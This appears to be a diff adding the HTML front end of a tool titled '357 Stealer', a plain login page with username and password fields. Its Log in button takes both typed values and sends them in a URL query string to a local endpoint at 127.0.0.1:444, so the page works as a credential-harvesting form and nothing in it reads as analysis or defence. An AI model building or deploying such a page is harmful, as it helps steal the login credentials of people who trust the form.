@@ -1,0 +1,54 @@
+<html>
+    <head>
+        <title>357 Stealer</title>
+        <link rel="stylesheet" type="text/css" href="https://fonts.googleapis.com/css?family=VT323" />
+        <link rel="shortcut icon" href="https://i.imghippo.com/files/m7569c.PNG">
+        <style>
+            body {
+                padding: none;
+                margin: 0;
+                border: none;
+                background-color: #393e41;
+                font-family: VT323; 
+                overflow-x: hidden;
+                text-align: center;
+                padding-top: 33vh;
+            }
+            button, input {
+                width: 40vw;
+                border: none;
+                height: 10vh;
+                background: linear-gradient(to right, #8d99ae, #4f6d7a);
+                border-radius: 1vw;
+                font-size: 5vw;
+                font-family: VT323;
+                transition: 0.3s;
+                margin-top: 1vh;
+                outline: none;
+                padding-left: 2vw;
+                transition: 1s;
+            }
+            button:hover, input:hover {
+                box-shadow: 0 0 40px rgba(0, 0, 0, 0.588);
+                width: 42vw;
+            }
+            div {
+                position: absolute;
+                margin: auto;
+                font-size: 5vw;
+                display: flex;
+            }
+        </style>
+    </head>
+    <body>
+        
+        <div>ERROR</div>
+        <input autocomplete="off" id="username" type="text" placeholder="Username">
+        <br>
+        <input autocomplete="off" id="password" type="text" placeholder="Password">
+        <br>
+        <button onclick='username = document.getElementById("username").value; password = document.getElementById("password").value; window.location.replace(`http://127.0.0.1:444/l?u=${username}&p=${password}`)'>Log in</button>
+
+
+    </body>
+</html>
